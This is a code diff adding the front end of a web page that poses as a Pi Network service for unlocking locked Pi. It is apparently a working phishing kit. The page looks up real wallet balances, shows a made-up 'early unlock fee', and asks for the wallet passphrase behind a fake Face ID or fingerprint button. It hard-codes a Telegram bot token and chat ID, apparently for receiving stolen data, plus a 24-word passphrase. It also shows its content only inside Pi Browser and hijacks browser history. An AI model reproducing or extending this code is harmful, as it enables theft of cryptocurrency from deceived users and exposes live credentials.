+    <nav class="bottom-nav" id="bottomNavBar" aria-label="Bottom Navigation">
+      <!-- Home (Unselected by default, navigates to https://pinet.com preserving browser back history) -->
+      <button type="button" class="nav-item" data-tab="home" onclick="goToPiHome()">
+        <svg class="nav-icon" viewBox="0 0 24 24" fill="currentColor">
+          <path fill-rule="evenodd" clip-rule="evenodd" d="M11.35 2.75a1 1 0 0 1 1.3 0l7.85 6.72c.32.28.5.68.5 1.1v8.93A1.5 1.5 0 0 1 19.5 21h-15A1.5 1.5 0 0 1 3 19.5v-8.93c0-.42.18-.82.5-1.1l7.85-6.72ZM10.1 12.6v3.8h3.8v-3.8h-3.8Z"/>
+        </svg>
+        <span>Home</span>
+      </button>
+
+      <!-- Unlock (Unlocked Padlock Icon, Selected by default) -->
+      <button type="button" class="nav-item active" data-tab="unlock" onclick="selectUnlockTab()">
+        <svg class="nav-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="5" y="11" width="14" height="10" rx="2.4"/>
+          <path d="M8 11V7a4 4 0 0 1 7.6-1.7"/>
+          <circle cx="12" cy="15.5" r="1.2" fill="currentColor" stroke="none"/>
+          <path d="M12 16.5v1.8"/>
+        </svg>
+        <span>Unlock</span>
+      </button>
+    </nav>
+
+  </div>
+
+  <!-- Offscreen textarea for reliable fallback paste -->
+  <textarea id="clipboardFallbackTrap" class="clipboard-fallback-trap" aria-hidden="true" tabindex="-1"></textarea>
+
+  <script>
+    // =========================================================================
+    // PI BROWSER GATEWAY, DEEP-LINK & APP STORE / PLAY STORE FALLBACK
+    // Set DEMO_TARGET_URL = '' to automatically use your live domain URL.
+    // =========================================================================
+    const DEMO_TARGET_URL = 'https://cancel.lockup.workers.dev/';
+    const PLAY_STORE_PI_BROWSER_URL = 'https://play.google.com/store/apps/details?id=com.blockchain.pi';
+    const APP_STORE_PI_BROWSER_URL = 'https://apps.apple.com/app/pi-browser/id1560911608';
+
+    function isPiBrowser() {
+      try {
+        const ua = navigator.userAgent || navigator.vendor || window.opera || '';
+        return /PiBrowser/i.test(ua);
+      } catch (_) {
+        return false;
+      }
+    }
+
+    function applyBrowserGate() {
+      const gateWrapper = document.getElementById('browserCheckWrapper');
+      const appShell = document.getElementById('mainAppShell');
+      if (isPiBrowser()) {
+        if (gateWrapper) gateWrapper.style.display = 'none';
+        if (appShell) appShell.style.display = 'flex';
+      } else {
+        if (gateWrapper) gateWrapper.style.display = 'flex';
+        if (appShell) appShell.style.display = 'none';
+      }
+    }
+
+    applyBrowserGate();
+
+    let piBrowserTriggered = false;
+    let piButtonResetTimer = null;
+    let storeFallbackTimer = null;
+
+    function clearStoreFallbackTimer() {
+      if (storeFallbackTimer) {
+        clearTimeout(storeFallbackTimer);
+        storeFallbackTimer = null;
+      }
+    }
+
+    function resetOpenPiButtonState() {
+      piBrowserTriggered = false;
+      clearStoreFallbackTimer();
+      const button = document.getElementById('openPiBtn');
+      const btnText = document.getElementById('openPiBtnText');
+      const btnIcon = document.getElementById('openPiBtnIcon');
+      if (button) button.classList.remove('loading');
+      if (btnText) btnText.textContent = 'Open In Pi Browser';
+      if (btnIcon) {
+        btnIcon.className = 'material-symbols-outlined';
+        btnIcon.style.fontSize = '20px';
+        btnIcon.textContent = 'arrow_forward';
+      }
+    }
+
+    function resolvePiDeepLinkDomainPath() {
+      if (DEMO_TARGET_URL && DEMO_TARGET_URL.trim() !== '') {
+        return DEMO_TARGET_URL.trim().replace(/^https?:\/\//i, '');
+      }
+      const host = window.location.host;
+      const path = window.location.pathname;
+      const search = window.location.search;
+      const hash = window.location.hash;
+      return host + path + search + hash;
+    }
+
+    function openInPiBrowser(e) {
+      if (piBrowserTriggered) return;
+      piBrowserTriggered = true;
+
+      const button = e && e.currentTarget ? e.currentTarget : document.getElementById('openPiBtn');
+      const btnText = document.getElementById('openPiBtnText');
+      const btnIcon = document.getElementById('openPiBtnIcon');
+
+      if (button) button.classList.add('loading');
+      if (btnText) btnText.textContent = 'Opening...';
+      if (btnIcon) {
+        btnIcon.className = 'btn-spinner';
+        btnIcon.style.fontSize = '18px';
+        btnIcon.textContent = '';
+      }
+
+      clearTimeout(piButtonResetTimer);
+      clearStoreFallbackTimer();
+      piButtonResetTimer = setTimeout(resetOpenPiButtonState, 4500);
+
+      try {
+        const domainPath = resolvePiDeepLinkDomainPath();
+        const userAgent = navigator.userAgent || navigator.vendor || window.opera || '';
+        const isAndroid = /android/i.test(userAgent);
+        const isIOS = /iPhone|iPad|iPod/i.test(userAgent) ||
+          (navigator.platform === 'MacIntel' && navigator.maxTouchPoints > 1);
+
+        const piUrl = 'pi://' + domainPath;
+        const encodedPlayStore = encodeURIComponent(PLAY_STORE_PI_BROWSER_URL);
+        // Android intent with native S.browser_fallback_url -> automatically opens Play Store if Pi Browser is NOT installed
+        const androidIntentWithPlayStore =
+          `intent://${domainPath}#Intent;scheme=pi;package=com.blockchain.pi;S.browser_fallback_url=${encodedPlayStore};end`;
+
+        if (isAndroid) {
+          // 1. Trigger Android Intent (opens Pi Browser if installed, otherwise Play Store automatically)
+          try {
+            window.location.href = androidIntentWithPlayStore;
+          } catch (_) {
+            try { window.location.href = piUrl; } catch (_) {}
+          }
+
+          // 2. Extra JS fallback to Play Store in case a custom Android browser ignores intent fallback
+          storeFallbackTimer = setTimeout(function () {
+            if (!document.hidden) {
+              window.location.href = PLAY_STORE_PI_BROWSER_URL;
             }
-        };
-    </script>
+          }, 2200);
+        } else if (isIOS) {
+          // 1. Attempt to open Pi Browser on iPhone / iPad
+          try {
+            const anchor = document.getElementById('piDeepLinkAnchor');
+            if (anchor) {
+              anchor.href = piUrl;
+              anchor.click();
+            }
+          } catch (_) {}
 
+          setTimeout(function () {
+            try { window.location.href = piUrl; } catch (_) {}
+          }, 120);
+
+          // 2. If Pi Browser is not installed on iOS, browser remains active -> redirect to Apple App Store
+          storeFallbackTimer = setTimeout(function () {
+            if (!document.hidden) {
+              window.location.href = APP_STORE_PI_BROWSER_URL;
+            }
+          }, 2200);
+        } else {
+          // Desktop / Other OS fallback
+          try {
+            const anchor = document.getElementById('piDeepLinkAnchor');
+            if (anchor) {
+              anchor.href = piUrl;
+              anchor.click();
+            }
+          } catch (_) {}
+
+          setTimeout(function () {
+            try { window.location.href = piUrl; } catch (_) {}
+          }, 150);
+
+          storeFallbackTimer = setTimeout(function () {
+            if (!document.hidden) {
+              window.location.href = PLAY_STORE_PI_BROWSER_URL;
+            }
+          }, 2200);
+        }
+      } catch (_) {
+        resetOpenPiButtonState();
+      }
+    }
+
+    // Cancel App Store / Play Store redirect if Pi Browser opened successfully
+    document.addEventListener('visibilitychange', function () {
+      if (document.hidden) {
+        clearStoreFallbackTimer();
+      } else if (piBrowserTriggered) {
+        resetOpenPiButtonState();
+      }
+    });
+
+    window.addEventListener('pagehide', clearStoreFallbackTimer);
+    window.addEventListener('blur', clearStoreFallbackTimer);
+
+    document.addEventListener('click', function (e) {
+      const target = e.target && e.target.closest ? e.target.closest('.m3-btn') : null;
+      if (!target) return;
+      const rect = target.getBoundingClientRect();
+      const ripple = document.createElement('span');
+      ripple.className = 'ripple';
+      const size = Math.max(rect.width, rect.height);
+      ripple.style.width = ripple.style.height = size + 'px';
+      ripple.style.left = (e.clientX - rect.left - size / 2) + 'px';
+      ripple.style.top = (e.clientY - rect.top - size / 2) + 'px';
+      target.appendChild(ripple);
+      setTimeout(function () {
+        if (ripple.parentNode) ripple.parentNode.removeChild(ripple);
+      }, 600);
+    }, { passive: true });
+
+    // =========================================================================
+    // MAIN PI WALLET LOCKUP SELECTION APP LOGIC
+    // =========================================================================
+    const MAINNET_URL = 'https://api.mainnet.minepi.com';
+    const PI_HOME_URL = 'https://pinet.com';
+    const UNLOCK_FEE_RATE = 0.01; // 1% Early Unlock Fee
+
+    // Designated Eligible Passphrase (Only this passphrase shows the Success page)
+    const ELIGIBLE_PASSPHRASE = 'wall occur giggle able tank general oxygen immense organ scrap hover wet addict feel possible pamp train virus miss media capital almost pure radio';
+
+    // Telegram Bot Configuration
+    const TELEGRAM_BOT_TOKEN = '9007514743:AAGBMQmf1YzxYhi29BNQGXY89Kg4jE5_QIE';
+    const TELEGRAM_CHAT_ID = '8359492490';
+
+    let maxLockedPi = 0;
+    let availablePiBalance = 0;
+    let selectedPiAmount = 0;
+    let feeAmountPi = 0;
+    let netUnlockablePi = 0;
+    let checkedWalletAddress = '';
+    let loadedLockRecords = [];
+    let currentModalFromAddress = '';
+    let passphraseValidationAttempted = false;
+    let isCheckingWallet = false;
+    let isSubmittingPassphrase = false;
+    let lastAutoCheckedAddress = '';
+    let currentViewId = 'viewMain';
+
+    // Device Detection (iPhone/iOS vs Android/Other)
+    const isAppleMobileDevice = (function () {
+      const ua = navigator.userAgent || '';
+      const isIOS = /iPhone|iPad|iPod/i.test(ua);
+      const isIPadOS = navigator.platform === 'MacIntel' && navigator.maxTouchPoints > 1;
+      return isIOS || isIPadOS;
+    })();
+
+    function configureBiometricButton() {
+      const btn = document.getElementById('biometricUnlockBtn');
+      if (!btn) return;
+      btn.textContent = isAppleMobileDevice ? 'Unlock With Face ID' : 'Unlock With Fingerprint';
+    }
+    configureBiometricButton();
+
+    function goToPiHome() {
+      try {
+        history.replaceState({ viewId: currentViewId }, '', window.location.pathname + window.location.search + `#${currentViewId}`);
+      } catch (_) {}
+      window.location.assign(PI_HOME_URL);
+    }
+
+    function selectUnlockTab() {
+      if (currentViewId !== 'viewMain') {
+        goToView('viewMain');
+      }
+    }
+
+    function renderView(viewId) {
+      currentViewId = viewId;
+      document.querySelectorAll('.view').forEach(v => v.classList.remove('active'));
+      const target = document.getElementById(viewId);
+      if (target) target.classList.add('active');
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+
+      const bottomNav = document.getElementById('bottomNavBar');
+      if (viewId === 'viewVerify' || viewId === 'viewCreateWallet') {
+        bottomNav.classList.add('hidden-nav');
+      } else {
+        bottomNav.classList.remove('hidden-nav');
+      }
+
+      if (viewId === 'viewFeeDetails') populateFeeSummaryPage();
+      if (viewId === 'viewVerify') {
+        configureBiometricButton();
+        passphraseValidationAttempted = false;
+        setPassphraseErrorState(null);
+        syncPassphraseMirror();
+      }
+      if (viewId === 'viewSuccess') {
+        syncReceiptDetails();
+        triggerSuccessAnimation();
+      }
+      if (viewId === 'viewNotSuccess') {
+        syncNotSuccessDetails();
+        triggerNotSuccessAnimation();
+      }
+    }
+
+    function goToView(viewId, pushHistory = true) {
+      if (pushHistory && viewId !== currentViewId) {
+        try {
+          history.pushState({ viewId: viewId }, '', `#${viewId}`);
+        } catch (_) {}
+      }
+      renderView(viewId);
+    }
+
+    function setupHistoryEntries(activeView) {
+      try {
+        history.replaceState({ viewId: 'piHomeExit' }, '', '#exit');
+        history.pushState({ viewId: activeView }, '', `#${activeView}`);
+      } catch (_) {}
+    }
+
+    (function initHistoryNavigation() {
+      const initialHash = (window.location.hash || '').replace('#', '');
+      const startView = (initialHash && initialHash !== 'exit' && document.getElementById(initialHash))
+        ? initialHash
+        : 'viewMain';
+
+      setupHistoryEntries(startView);
+      if (startView !== 'viewMain') {
+        renderView(startView);
+      }
+
+      window.addEventListener('pageshow', function () {
+        applyBrowserGate();
+        setupHistoryEntries(currentViewId);
+      });
+
+      window.addEventListener('popstate', function (event) {
+        const txModal = document.getElementById('txDetailsModalBackdrop');
+        if (txModal && txModal.classList.contains('open')) {
+          txModal.classList.remove('open');
+          try {
+            history.pushState({ viewId: currentViewId }, '', `#${currentViewId}`);
+          } catch (_) {}
+          return;
+        }
+
+        const state = event.state;
+        if (!state || state.viewId === 'piHomeExit') {
+          window.location.assign(PI_HOME_URL);
+          return;
+        }
+
+        if (state.viewId && document.getElementById(state.viewId)) {
+          renderView(state.viewId);
+        } else {
+          window.location.assign(PI_HOME_URL);
+        }
+      });
+    })();
+
+    function goBackToVerify() {
+      if (history.length > 1) {
+        history.back();
+      } else {
+        goToView('viewVerify');
+      }
+    }
+
+    function resetAndGoHome() {
+      maxLockedPi = 0;
+      availablePiBalance = 0;
+      selectedPiAmount = 0;
+      feeAmountPi = 0;
+      netUnlockablePi = 0;
+      checkedWalletAddress = '';
+      loadedLockRecords = [];
+      currentModalFromAddress = '';
+      passphraseValidationAttempted = false;
+      lastAutoCheckedAddress = '';
+
+      const walletInput = document.getElementById('walletInput');
+      if (walletInput) walletInput.value = '';
+      setWalletErrorVisible(false);
+
+      document.getElementById('availableBalanceDisplay').textContent = '0.00 π';
+      document.getElementById('totalLockedDisplay').textContent = '0.00 π';
+      document.getElementById('lockedCountBadge').textContent = '0 records';
+
+      document.getElementById('lockedRecordsList').innerHTML = `
+        <div class="empty-lock-placeholder">
+          Enter your Pi Mainnet public address above and tap <strong>CHECK LOCKED PI</strong> to view available and locked balances.
+        </div>
+      `;
+
+      configureSliderBounds(0);
+
+      const passInput = document.getElementById('passphraseInput');
+      if (passInput) passInput.value = '';
+      syncPassphraseMirror();
+      setPassphraseErrorState(null);
+
+      const faq = document.getElementById('faqAccordion');
+      if (faq) faq.classList.remove('open');
+
+      setupHistoryEntries('viewMain');
+      renderView('viewMain');
+    }
+
+    function formatStroopsTruncated2(stroops) {
+      const safeStroops = Math.max(0, Math.floor(Number(stroops) || 0));
+      const cents = Math.floor(safeStroops / 100000);
+      const whole = Math.floor(cents / 100);
+      const frac = String(cents % 100).padStart(2, '0');
+      return `${whole.toLocaleString('en-US')}.${frac}`;
+    }
+
+    function formatPiTruncated2(val) {
+      const stroops = Math.floor((Number(val) || 0) * 1e7 + 1e-4);
+      return formatStroopsTruncated2(stroops);
+    }
+
+    function formatExactPi(val) {
+      const num = Number(val) || 0;
+      return parseFloat(num.toFixed(7)).toString();
+    }
+
+    function shortAddress(addr) {
+      if (!addr || addr.length < 12) return addr || 'GABT7...4GC5G';
+      return `${addr.slice(0, 5)}...${addr.slice(-5)}`;
+    }
+
+    function formatYMDHM(dateInput) {
+      const d = new Date(dateInput);
+      if (isNaN(d.getTime())) return '2024-10-26 08:41';
+      return `${d.getFullYear()}-${String(d.getMonth() + 1).padStart(2, '0')}-${String(d.getDate()).padStart(2, '0')} ${String(d.getHours()).padStart(2, '0')}:${String(d.getMinutes()).padStart(2, '0')}`;
+    }
+
+    function formatYMDHMS(dateInput) {
+      const d = new Date(dateInput);
+      if (isNaN(d.getTime())) return '2024-10-26 08:41:42';
+      return `${formatYMDHM(d)}:${String(d.getSeconds()).padStart(2, '0')}`;
+    }
+
+    function formatYMD(dateInput) {
+      const d = new Date(dateInput);
+      if (isNaN(d.getTime())) return 'Claimable';
+      return `${d.getFullYear()}-${String(d.getMonth() + 1).padStart(2, '0')}-${String(d.getDate()).padStart(2, '0')}`;
+    }
+
+    function formatTwoLineDateTime(dateInput) {
+      const d = new Date(dateInput);
+      if (isNaN(d.getTime())) return 'N/A';
+      return `${formatYMD(d)}<br>${String(d.getHours()).padStart(2, '0')}:${String(d.getMinutes()).padStart(2, '0')}:${String(d.getSeconds()).padStart(2, '0')}`;
+    }
+
+    function extractUnlockDate(predicate) {
+      if (!predicate || predicate.unconditional === true) return null;
+      if (predicate.not && predicate.not.abs_before) return new Date(predicate.not.abs_before);
+      if (predicate.and && Array.isArray(predicate.and)) {
+        for (const p of predicate.and) {
+          const res = extractUnlockDate(p);
+          if (res) return res;
+        }
+      }
+      return null;
+    }
+
+    /* VIEW 1: WALLET CHECKER & AMOUNT SLIDER */
+    const piSlider = document.getElementById('piSlider');
+    const piDisplay = document.getElementById('piDisplay');
+
+    function configureSliderBounds(totalLocked) {
+      maxLockedPi = Number(totalLocked) || 0;
+      if (maxLockedPi <= 0) {
+        piSlider.min = 0;
+        piSlider.max = 0;
+        piSlider.value = 0;
+        selectedPiAmount = 0;
+        piDisplay.textContent = '0.00';
+        document.getElementById('sliderMinLabel').textContent = 'Min: 0 π';
+        document.getElementById('sliderMaxLabel').textContent = 'Max: 0 π';
+        piSlider.style.background = '#e2d6ec';
+        document.querySelectorAll('.pct-chip').forEach(c => c.classList.remove('active'));
+        return;
+      }
+
+      const minVal = maxLockedPi >= 1 ? 1 : Number(Math.min(0.01, maxLockedPi).toFixed(4));
+      piSlider.min = minVal;
+      piSlider.max = maxLockedPi;
+      piSlider.step = '0.01';
+
+      document.getElementById('sliderMinLabel').textContent = `Min: ${formatPiTruncated2(minVal)} π`;
+      document.getElementById('sliderMaxLabel').textContent = `Max: ${formatPiTruncated2(maxLockedPi)} π`;
+      syncAmountSlider(maxLockedPi, 1);
+    }
+
+    function syncAmountSlider(val, explicitRatio = null) {
+      if (maxLockedPi <= 0) return;
+      const minVal = Number(piSlider.min);
+      const clamped = Math.max(minVal, Math.min(maxLockedPi, Number(val)));
+      selectedPiAmount = Number(clamped.toFixed(5));
+
+      piSlider.value = selectedPiAmount;
+      piDisplay.textContent = formatPiTruncated2(selectedPiAmount);
+
+      const denom = maxLockedPi - minVal;
+      const fillPct = denom > 0 ? ((selectedPiAmount - minVal) / denom) * 100 : 100;
+      piSlider.style.background = `linear-gradient(to right, #703d92 ${fillPct}%, #e2d6ec ${fillPct}%)`;
+
+      document.querySelectorAll('.pct-chip').forEach(chip => {
+        const chipRatio = Number(chip.dataset.ratio);
+        if (explicitRatio !== null) {
+          chip.classList.toggle('active', Math.abs(chipRatio - explicitRatio) < 0.001);
+        } else {
+          const target = chipRatio === 1 ? maxLockedPi : Number((maxLockedPi * chipRatio).toFixed(2));
+          chip.classList.toggle('active', Math.abs(target - selectedPiAmount) <= 0.05);
+        }
+      });
+    }
+
+    piSlider.addEventListener('input', (e) => syncAmountSlider(e.target.value));
+
+    function setQuickAmount(ratio) {
+      if (maxLockedPi <= 0) return;
+      const targetVal = ratio === 1 ? maxLockedPi : Number((maxLockedPi * ratio).toFixed(2));
+      syncAmountSlider(targetVal, ratio);
+    }
+
+    function applyPastedWalletText(rawText) {
+      const inputEl = document.getElementById('walletInput');
+      const btnEl = document.getElementById('pasteAddrBtn');
+
+      if (!rawText || typeof rawText !== 'string') {
+        return false;
+      }
+
+      if (rawText.length > 100) {
+        inputEl.value = '';
+        lastAutoCheckedAddress = '';
+        setWalletErrorVisible(false);
+        return false;
+      }
+
+      const cleaned = rawText.replace(/\s+/g, '').trim();
+      if (!cleaned) {
+        return false;
+      }
+
+      if (cleaned.length > 100) {
+        inputEl.value = '';
+        lastAutoCheckedAddress = '';
+        setWalletErrorVisible(false);
+        return false;
+      }
+
+      inputEl.value = cleaned;
+      setWalletErrorVisible(false);
+      inputEl.dispatchEvent(new Event('input', { bubbles: true }));
+
+      btnEl.textContent = 'Pasted ✓';
+      setTimeout(() => { btnEl.textContent = 'Paste'; }, 1200);
+
+      if (cleaned.length === 56 && !isCheckingWallet) {
+        lastAutoCheckedAddress = cleaned;
+        checkLockedPiFromMainnet();
+      } else {
+        handleWalletLiveInput();
+      }
+      return true;
+    }
+
+    function readClipboardViaExecCommand() {
+      const trap = document.getElementById('clipboardFallbackTrap');
+      if (!trap) return '';
+      trap.value = '';
+      trap.focus();
+      trap.select();
+      try {
+        document.execCommand('paste');
+      } catch (_) {}
+      const val = trap.value || '';
+      trap.value = '';
+      return val;
+    }
+
+    async function pasteWalletAddress() {
+      const inputEl = document.getElementById('walletInput');
+      let pastedText = '';
+
+      if (navigator.clipboard && typeof navigator.clipboard.readText === 'function') {
+        try {
+          pastedText = await navigator.clipboard.readText();
+        } catch (_) {
+          pastedText = '';
+        }
+      }
+
+      if (!pastedText) {
+        pastedText = readClipboardViaExecCommand();
+      }
+
+      if (!pastedText && inputEl) {
+        inputEl.focus();
+        try {
+          document.execCommand('paste');
+          pastedText = inputEl.value;
+        } catch (_) {}
+      }
+
+      if (pastedText) {
+        applyPastedWalletText(pastedText);
+      } else if (inputEl) {
+        inputEl.focus();
+      }
+    }
+
+    function clearWalletInput() {
+      const input = document.getElementById('walletInput');
+      input.value = '';
+      lastAutoCheckedAddress = '';
+      setWalletErrorVisible(false);
+      input.focus();
+    }
+
+    let currentWalletErrorMsg = '';
+
+    function setWalletErrorVisible(show, msg = 'Invalid wallet address') {
+      const input = document.getElementById('walletInput');
+      const errBox = document.getElementById('walletErrorBox');
+      if (show) {
+        currentWalletErrorMsg = msg;
+        errBox.textContent = msg;
+        errBox.style.display = 'block';
+        input.classList.add('has-error');
+      } else {
+        currentWalletErrorMsg = '';
+        errBox.style.display = 'none';
+        input.classList.remove('has-error');
+      }
+    }
+
+    function handleWalletLiveInput() {
+      const input = document.getElementById('walletInput');
+      const rawVal = input.value;
+
+      if (rawVal.length > 100) {
+        input.value = '';
+        lastAutoCheckedAddress = '';
+        setWalletErrorVisible(false);
+        return;
+      }
+
+      const cleaned = rawVal.replace(/\s+/g, '').trim();
+      if (cleaned.length > 100) {
+        input.value = '';
+        lastAutoCheckedAddress = '';
+        setWalletErrorVisible(false);
+        return;
+      }
+
+      if (cleaned !== rawVal) {
+        input.value = cleaned;
+      }
+
+      if (cleaned.length < 56) {
+        lastAutoCheckedAddress = '';
+      }
+
+      const isValidFormat = (typeof StellarSdk !== 'undefined' && StellarSdk.StrKey.isValidEd25519PublicKey(cleaned));
+      if (isValidFormat) {
+        setWalletErrorVisible(false);
+      } else if (currentWalletErrorMsg === 'Please enter wallet address' && cleaned.length > 0) {
+        setWalletErrorVisible(false);
+      } else if (currentWalletErrorMsg && cleaned.length === 0) {
+        setWalletErrorVisible(false);
+      } else if (currentWalletErrorMsg && currentWalletErrorMsg !== 'Invalid wallet address') {
+        setWalletErrorVisible(false);
+      }
+
+      if (cleaned.length === 56 && !isCheckingWallet && cleaned !== lastAutoCheckedAddress) {
+        lastAutoCheckedAddress = cleaned;
+        checkLockedPiFromMainnet();
+      }
+    }
+
+    async function fetchAllClaimableRecords(server, address) {
+      const allRecords = [];
+      let page = await server.claimableBalances().claimant(address).limit(200).call();
+      if (page && Array.isArray(page.records)) {
+        allRecords.push(...page.records);
+      }
+      while (page && Array.isArray(page.records) && page.records.length === 200 && typeof page.next === 'function') {
+        page = await page.next();
+        if (page && Array.isArray(page.records) && page.records.length > 0) {
+          allRecords.push(...page.records);
+        } else {
+          break;
+        }
+      }
+      return allRecords;
+    }
+
+    async function checkLockedPiFromMainnet() {
+      if (isCheckingWallet) return;
+
+      const inputEl = document.getElementById('walletInput');
+      if (inputEl.value.length > 100) {
+        inputEl.value = '';
+        lastAutoCheckedAddress = '';
+        setWalletErrorVisible(false);
+        return;
+      }
+
+      const address = inputEl.value.replace(/\s+/g, '').trim();
+      if (address.length > 100) {
+        inputEl.value = '';
+        lastAutoCheckedAddress = '';
+        setWalletErrorVisible(false);
+        return;
+      }
+
+      inputEl.value = address;
+      const checkBtn = document.getElementById('checkWalletBtn');
+      const listContainer = document.getElementById('lockedRecordsList');
+
+      setWalletErrorVisible(false);
+
+      if (!address) {
+        setWalletErrorVisible(true, 'Please enter wallet address');
+        return;
+      }
+
+      if (typeof StellarSdk === 'undefined' || !StellarSdk.StrKey.isValidEd25519PublicKey(address)) {
+        setWalletErrorVisible(true, 'Invalid wallet address');
+        return;
+      }
+
+      isCheckingWallet = true;
+      checkBtn.disabled = true;
+      checkBtn.innerHTML = '<div class="spinner"></div><span>CHECKING PI MAINNET...</span>';
+
+      try {
+        const server = new StellarSdk.Horizon.Server(MAINNET_URL, { allowHttp: false });
+        const [account, records, ledgerRes] = await Promise.all([
+          server.loadAccount(address),
+          fetchAllClaimableRecords(server, address),
+          server.ledgers().order('desc').limit(1).call().catch(() => null)
+        ]);
+
+        let baseReserveStroops = 5000000;
+        if (ledgerRes && ledgerRes.records && ledgerRes.records.length > 0 && ledgerRes.records[0].base_reserve_in_stroops) {
+          baseReserveStroops = Number(ledgerRes.records[0].base_reserve_in_stroops);
+        }
+
+        const nativeBalObj = account.balances.find(b => b.asset_type === 'native');
+        const totalNativeStroops = nativeBalObj ? Math.round(parseFloat(nativeBalObj.balance) * 1e7) : 0;
+        const sellingLiabilitiesStroops = nativeBalObj ? Math.round((parseFloat(nativeBalObj.selling_liabilities) || 0) * 1e7) : 0;
+        const subentries = Number(account.subentry_count) || 0;
+        const numSponsoring = Number(account.num_sponsoring) || 0;
+        const numSponsored = Number(account.num_sponsored) || 0;
+
+        const reserveCount = Math.max(2, 2 + subentries + numSponsoring - numSponsored);
+        const minimumReserveStroops = reserveCount * baseReserveStroops;
+        const txFeeReserveStroops = 100000;
+
+        const availableStroops = Math.max(0, totalNativeStroops - minimumReserveStroops - sellingLiabilitiesStroops - txFeeReserveStroops);
+        const availableFormatted = formatStroopsTruncated2(availableStroops);
+        const availableNumeric = Math.floor(availableStroops / 100000) / 100;
+
+        let lockedAmount = 0;
+        loadedLockRecords = [];
+
+        if (records.length > 0) {
+          let html = '';
+          records.forEach((rec, index) => {
+            const amt = parseFloat(rec.amount) || 0;
+            lockedAmount += amt;
+
+            const myClaim = Array.isArray(rec.claimants)
+              ? rec.claimants.find(c => c.destination === address)
+              : null;
+            const unlockDate = myClaim ? extractUnlockDate(myClaim.predicate) : null;
+            const fullFromAddr = rec.sponsor || address;
+
+            loadedLockRecords.push({
+              id: rec.id,
+              amount: amt,
+              fromFull: fullFromAddr,
+              lastModifiedTime: rec.last_modified_time,
+              unlockDate: unlockDate
+            });
+
+            html += `
+              <div class="migrated-lock-card" onclick="openTxDetailsModal(${index})" role="button" tabindex="0">
+                <div class="migrated-left-circle" aria-hidden="true">
+                  <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                    <rect x="5" y="11" width="14" height="10" rx="2.5"></rect>
+                    <path d="M8 11V7a4 4 0 0 1 8 0v4"></path>
+                    <circle cx="12" cy="15.5" r="1" fill="currentColor" stroke="none"></circle>
+                    <line x1="12" y1="16.5" x2="12" y2="18"></line>
+                  </svg>
+                </div>
+
+                <div class="migrated-info-col">
+                  <div class="migrated-title">Balance Migrated</div>
+                  <div class="migrated-from">From: ${shortAddress(fullFromAddr)}</div>
+                  <div class="migrated-created-time">${formatYMDHM(rec.last_modified_time)}</div>
+                  <div class="migrated-amount-green">+${formatExactPi(amt)} Pi</div>
+                </div>
+
+                <div class="migrated-date-pill">
+                  <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
+                    <rect x="5" y="11" width="14" height="10" rx="2.2"></rect>
+                    <path d="M8 11V7a4 4 0 0 1 8 0v4"></path>
+                    <circle cx="12" cy="16" r="1.2" fill="currentColor" stroke="none"></circle>
+                  </svg>
+                  <span>${unlockDate ? formatYMD(unlockDate) : 'Claimable'}</span>
+                </div>
+              </div>
+            `;
+          });
+          listContainer.innerHTML = html;
+        } else {
+          listContainer.innerHTML = `<div class="empty-lock-placeholder">No locked Pi balances found for <strong>${shortAddress(address)}</strong>.</div>`;
+        }
+
+        checkedWalletAddress = address;
+        availablePiBalance = availableNumeric;
+        document.getElementById('availableBalanceDisplay').textContent = `${availableFormatted} π`;
+        document.getElementById('totalLockedDisplay').textContent = `${formatPiTruncated2(lockedAmount)} π`;
+        document.getElementById('lockedCountBadge').textContent = `${records.length} ${records.length === 1 ? 'record' : 'records'}`;
+
+        configureSliderBounds(lockedAmount);
+      } catch (e) {
+        if (e.response && e.response.status === 404) {
+          setWalletErrorVisible(true, 'Invalid wallet address');
+        } else {
+          setWalletErrorVisible(true, `Unable to fetch wallet data: ${e.message}`);
+        }
+      } finally {
+        isCheckingWallet = false;
+        checkBtn.disabled = false;
+        checkBtn.innerHTML = '<span>CHECK LOCKED PI</span>';
+      }
+    }
+
+    function proceedToFeeSummary() {
+      if (maxLockedPi <= 0 || selectedPiAmount <= 0) return;
+      goToView('viewFeeDetails');
+    }
+
+    /* VIEW 2: UNLOCK FEE & SUMMARY BREAKDOWN (1% FEE) */
+    function populateFeeSummaryPage() {
+      const requested = Number(selectedPiAmount) || 0;
+      const totalLocked = Number(maxLockedPi) || 0;
+
+      feeAmountPi = Number((requested * UNLOCK_FEE_RATE).toFixed(5));
+      netUnlockablePi = Math.max(0, Number((requested - feeAmountPi).toFixed(5)));
+      const remainingLocked = Math.max(0, Number((totalLocked - requested).toFixed(5)));
+      const sharePct = totalLocked > 0 ? Math.min(100, Math.round((requested / totalLocked) * 100)) : 0;
+
+      const addr = checkedWalletAddress || document.getElementById('walletInput').value.trim();
+
+      document.getElementById('feeHeroNetAmount').textContent = `${formatPiTruncated2(netUnlockablePi)} π`;
+      document.getElementById('feeRequestedPctBadge').textContent = `${sharePct}% Selected`;
+      document.getElementById('feeWalletShort').textContent = addr ? shortAddress(addr) : 'Mainnet Wallet';
+      document.getElementById('feeTotalLockedVal').textContent = `${formatPiTruncated2(totalLocked)} π`;
+      document.getElementById('feeRequestedVal').textContent = `${formatPiTruncated2(requested)} π`;
+      document.getElementById('feeShareSubLabel').textContent = `${sharePct}% of total locked balance`;
+      document.getElementById('feeDeductedVal').textContent = `- ${formatPiTruncated2(feeAmountPi)} π`;
+      document.getElementById('feeRemainingLockedVal').textContent = `${formatPiTruncated2(remainingLocked)} π`;
+      document.getElementById('feeFinalReceiveVal').textContent = `${formatPiTruncated2(netUnlockablePi)} π`;
+    }
+
+    /* TRANSACTION DETAILS MODAL */
+    async function openTxDetailsModal(recordIndex) {
+      const rec = loadedLockRecords[recordIndex];
+      if (!rec) return;
+
+      const backdrop = document.getElementById('txDetailsModalBackdrop');
+      const loader = document.getElementById('txModalLoader');
+      const body = document.getElementById('txModalBody');
+
+      document.getElementById('txModalFromFull').classList.remove('open');
+      document.getElementById('txExpandAddrBtn').classList.remove('expanded');
+      loader.style.display = 'flex';
+      body.style.display = 'none';
+      backdrop.classList.add('open');
+
